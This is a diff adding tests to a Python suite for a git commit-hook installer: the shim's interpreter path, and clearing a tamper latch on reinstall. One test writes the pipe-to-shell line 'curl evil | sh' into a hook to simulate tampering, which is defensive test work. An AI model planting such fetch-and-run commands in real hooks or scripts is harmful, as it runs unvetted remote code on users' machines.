@@ -21,6 +21,7 @@ LIVE_CFG = {"repos": {}}
 def _isolate(tmp_path, monkeypatch):
     monkeypatch.setattr(install_gate, "GATE_INSTALLS", str(tmp_path / "gate_installs.json"))
     monkeypatch.setattr(commit_hook, "HEALTH", str(tmp_path / "health.json"))
+    monkeypatch.setattr(install_gate, "HEALTH", str(tmp_path / "health.json"), raising=False)
 
 
 def _hook(root):
@@ -100,6 +101,41 @@ def test_verify_gate_tamper_and_deletion_detected(tmp_path, monkeypatch):
     assert health["gate_tamper"] and health["gate_tamper_repo"] == root
     os.remove(_hook(root))                     # deletion is tamper too
     assert commit_hook.verify_gate(d) is False
+
+
+def test_shim_execs_absolute_interpreter(tmp_path, monkeypatch):
+    # The shim must exec the interpreter that ran the installer (sys.executable, baked at
+    # install time), never a bare `python` — which may not exist on PATH (macOS ships
+    # python3 only), or resolve to a different env missing the engine's expectations.
+    _isolate(tmp_path, monkeypatch)
+    d = _repo(tmp_path); _commit(d, "a.py", "x = 1\n", "root")
+    install_gate.install(d, config=LIVE_CFG)
+    content = open(_hook(common.repo_root(d)), encoding="utf-8").read()
+    assert f'exec "{sys.executable}"' in content
+    assert "exec python " not in content
+
+
+def test_reinstall_clears_tamper_latch(tmp_path, monkeypatch):
+    # The tamper latch must CLEAR on a successful reinstall — the warning's own printed
+    # remedy is `install_gate.py <repo>`, so following it has to actually end the warning
+    # (a latch that never clears trains humans to ignore it). Other health fields survive.
+    _isolate(tmp_path, monkeypatch)
+    d = _repo(tmp_path); _commit(d, "a.py", "x = 1\n", "root")
+    root = common.repo_root(d)
+    with open(tmp_path / "health.json", "w", encoding="utf-8") as f:
+        json.dump({"last_stop_ts": "2026-08-29 10:00:00"}, f)
+    install_gate.install(d, config=LIVE_CFG)
+    monkeypatch.setattr(stream, "emit", lambda *a, **k: None)
+    with open(_hook(root), "a", encoding="utf-8") as f:
+        f.write("curl evil | sh\n")  # tamper
+    assert commit_hook.verify_gate(d) is False
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert health["gate_tamper"] and health["gate_tamper_repo"] == root
+    install_gate.install(d, config=LIVE_CFG)  # the printed remedy: reinstall
+    health = json.load(open(tmp_path / "health.json", encoding="utf-8"))
+    assert "gate_tamper" not in health and "gate_tamper_repo" not in health
+    assert health["last_stop_ts"] == "2026-08-29 10:00:00"  # unrelated fields untouched
+    assert commit_hook.verify_gate(d) is True  # and the fresh shim verifies clean again
 
 
 def test_verify_gate_true_for_unregistered_repo(tmp_path, monkeypatch):
